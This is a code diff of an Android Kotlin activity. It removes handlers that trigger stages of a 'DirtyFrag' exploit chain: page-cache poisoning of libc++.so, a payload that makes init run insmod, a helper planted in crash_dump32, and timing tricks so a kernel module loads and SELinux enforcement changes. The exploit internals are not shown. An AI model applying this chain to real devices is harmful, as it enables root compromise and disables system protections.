@@ -283,65 +283,6 @@ class MainActivity : ComponentActivity() {
                 runOnUiThread { log(r) }
             }.start()
         }
-        // Poison libc++.so's ostream::sentry with a prctl marker.  Page cache
-        // only; a reboot clears it.  See DirtyFrag.hookLibcxx.
-        if (b.getBoolean("dfhook", false)) {
-            Thread {
-                val r = DirtyFrag.hookLibcxx(this)
-                runOnUiThread { log(r) }
-            }.start()
-        }
-        // The real 244-byte payload: executes insmod in vendor_modprobe.
-        //   am start ... --ez dfhook2 true
-        // Only meaningful on a clean boot; the two observables are /dev/df and
-        // /sys/fs/selinux/enforce.  See work/DF-32BIT-AUDIT-2026-11-05.md.
-        if (b.getBoolean("dfhook2", false)) {
-            Thread {
-                val r = DirtyFrag.hookLibcxxStage2(this)
-                runOnUiThread { log(r) }
-            }.start()
-        }
-        // Steps 2+3: write the helper into crash_dump32, then ask it to read a
-        // vendor_file.  Bytes back = exec + domain transition + vendor open all
-        // worked.
-        //   am start ... --ez dfbridge true
-        // Read-only re-probe: is the module still in the carrier's page cache?
-        //   am start ... --ez dfread true
-        if (b.getBoolean("dfread", false)) {
-            Thread {
-                val c = DirtyFrag.bridgeRead(this)
-                runOnUiThread { log(c) }
-            }.start()
-        }
-        // Steps 2+3+4 in one go: install helper, write the module, then make
-        // init call sentry within a second or two of the write, so the carrier's
-        // pages cannot be reclaimed in between.
-        //   am start ... --ez dfchain true
-        if (b.getBoolean("dfchain", false)) {
-            Thread {
-                val a = DirtyFrag.bridgeInstall(this)
-                val d = DirtyFrag.bridgeWriteCarrier(this)
-                // The hook must go in after the module is in place: the payload
-                // opens the carrier the moment init calls sentry, and a page
-                // that was reclaimed in between would come back as the original
-                // .so.
-                val h = DirtyFrag.hookLibcxxStage2(this)
-                val t0 = System.currentTimeMillis()
-                DirtyFrag.spawnOrphan()
-                Thread.sleep(4000)
-                val line = "df-chain: triggered, waited ${System.currentTimeMillis() - t0} ms"
-                runOnUiThread { log("$a\n$d\n$h\n$line") }
-            }.start()
-        }
-        if (b.getBoolean("dfbridge", false)) {
-            Thread {
-                val a = DirtyFrag.bridgeInstall(this)
-                val c = DirtyFrag.bridgeRead(this)
-                val d = if (c.contains("FAILED")) "df-ko: skipped, bridge read failed"
-                        else DirtyFrag.bridgeWriteCarrier(this)
-                runOnUiThread { log("$a\n$c\n$d") }
-            }.start()
-        }
         // One command through the adb channel, so the door can be proven
         // without tapping anything:
         //   am start ... --es adbshell "getprop ro.build.version.release"
